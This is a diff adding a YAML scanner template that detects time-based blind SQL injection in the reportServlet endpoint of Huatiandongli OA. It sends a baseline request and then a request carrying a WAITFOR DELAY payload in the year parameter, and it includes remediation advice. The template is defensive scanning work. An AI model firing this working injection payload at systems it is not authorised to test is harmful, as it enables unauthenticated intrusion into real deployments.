@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0491
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /report/reportServlet?action=8
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: year=1&userName=1&startDate=1&endDate=1&dutyRule=1&resultPage=%2FreportJsp%2FshowReport.jsp
+    AdditionalParams: ""
+    Remark: 基线步骤：year 参数提交正常值，测量响应耗时
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /report/reportServlet?action=8
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: year=$payload&userName=1&startDate=1&endDate=1&dutyRule=1&resultPage=%2FreportJsp%2FshowReport.jsp
+    AdditionalParams: ""
+    Remark: 注入步骤：year 参数拼接 WAITFOR 延时（仅延时探测，不取数）
+    ExecuteCondition: ""
+    Payloads:
+      - 1';WAITFOR DELAY '0:0:5';--
+MatchRules:
+  - MatchType: time
+    ResponseIndex: 1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    DeltaMs: 4000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-89
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - sqli
+  - blind-sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 华天动力OA reportServlet SQL注入（时间盲注）
+    Description: |-
+      华天动力 OA 的 /report/reportServlet 报表接口（锐浪报表组件）把 year/userName 等
+      报表参数直接拼进 SQL（MSSQL），未认证即可注入。
+      （**基线时间盲注**）：第 1 步基线请求 year=1；第 2 步 year=1';WAITFOR DELAY '0:0:5';--；
+      注入步耗时 ≥ 基线 + 4000ms 即判定。基线在同趟内实测，自动适应目标负载。
+      已知边界：后端为 Oracle/MySQL 的部署对 WAITFOR 无响应（漏报）；慢网络抖动可能造成偶发误判，
+      命中后建议复核；只做延时探测，不取数不写数据。
+    Solution: 升级华天动力 OA 到官方修复版本；报表参数强制类型化并过滤分号/引号；reportServlet 增加鉴权；数据库账号最小权限。
+    AffectedProducts: 华天动力 OA（reportServlet/锐浪报表组件）
+  en:
+    Name: Huatiandongli OA reportServlet SQL Injection (time-based blind)
+    Description: |-
+      The /report/reportServlet reporting endpoint of Huatiandongli OA (Grid++ Report component)
+      concatenates report parameters (year/userName, etc.) into SQL (MSSQL), injectable without authentication.
+      Judgment basis (**baseline time-based blind**): step 1 baseline year=1; step 2
+      year=1';WAITFOR DELAY '0:0:5';--; the injected step taking ≥ baseline + 4000 ms confirms it. The baseline
+      is measured in the same pass, adapting to target load.
+      Known limitations: Oracle/MySQL backends do not respond to WAITFOR (miss); network jitter may cause rare
+      misjudgment — verify after a hit; delay probing only, no data access.
+    Solution: Upgrade Huatiandongli OA to the official fixed version; type-cast report parameters and filter semicolons/quotes; add authentication to reportServlet; least-privilege DB accounts.
+    AffectedProducts: Huatiandongli OA (reportServlet / Grid++ Report component)
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
